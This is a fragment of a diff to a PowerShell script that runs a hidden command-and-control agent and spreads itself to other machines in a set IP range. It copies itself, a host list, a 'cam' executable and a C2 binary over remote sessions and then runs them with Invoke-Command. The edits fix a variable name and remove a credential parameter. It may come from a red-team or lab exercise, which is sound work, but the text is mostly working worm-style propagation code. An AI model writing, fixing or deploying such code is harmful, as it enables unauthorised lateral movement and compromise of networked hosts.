@@ -133,7 +133,7 @@ try {
     } | Out-Null
 
     # Start local C2 agent
-    Start-Process -FilePath $C2Path -WindowStyle Hidden -Credential $adminCredential -ErrorAction SilentlyContinue
+    Start-Process -FilePath $C2Path -WindowStyle Hidden  -ErrorAction SilentlyContinue
 
     $allowedRangesPattern = "192.168.7[0-4].*"
     $selfMachine = $env:COMPUTERNAME
@@ -291,7 +291,7 @@ try {
             fileTransfer -session $session -sourcePath $selfPath -name $name
             fileTransfer -session $session -sourcePath $handledHostListPath -name "handledHosts.txt"
             fileTransfer -session $session -sourcePath $camPath -name $camExeName
-            fileTransfer -session $session -sourcePath $camAfterRunC2Path -name $C2ExeName
+            fileTransfer -session $session -sourcePath $afterRunC2Path -name $C2ExeName
 
             # Start the copy on remote
             Invoke-Command -Session $session -ScriptBlock {
